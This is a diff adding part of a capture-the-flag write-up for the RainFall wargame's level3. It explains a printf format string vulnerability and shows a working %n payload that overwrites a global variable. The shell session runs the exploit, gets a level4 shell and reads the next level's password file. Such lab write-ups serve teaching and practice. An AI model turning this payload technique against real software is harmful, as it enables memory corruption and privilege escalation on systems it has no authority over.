@@ -61,3 +61,28 @@ void main(void)
     return;
 }
 ```
+
+We can see that the string is being printed without a conversion specifier in `printf` which makes it vulnerable to a format string attack [01](https://owasp.org/www-community/attacks/Format_string_attack). This means we can read and write from and to the stack with the correct conversion specification as our input. `%p` will print stack addresses and `%n` will write the amounts of bytes previously printed to the specified address. 
+
+Now we need to find out the address of the global variable we want to override, which `ghidra` provides for us: `\x8c\x98\x04\x08`
+
+The value we need to override with is `0x40` which is 64 in decimal. With this we can now build our payload. 
+
+```python
+python -c 'print "\x8c\x98\x04\x08" + "A"*60 + "%4$n"'
+```
+
+First we need to put the address of our global variable `_m` on the stack and then write 60 characters to the stack to reach the value of 64 bytes combined with the 4 bytes of the `%n`, which we're going to write into the 4th position. 
+
+Let's run it:
+
+```shell
+level3@RainFall:~$ python -c 'print "\x8c\x98\x04\x08" + "A"*60 + "%4$n"' > /tmp/file
+level3@RainFall:~$ cat /tmp/file - | ./level3
+�AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+Wait what?!
+whoami
+level4
+cat ../level4/.pass
+b209ea91ad69ef36f2cf0fcbbc24c739fd10464cf545b20bea8572ebdc3c36fa
+```
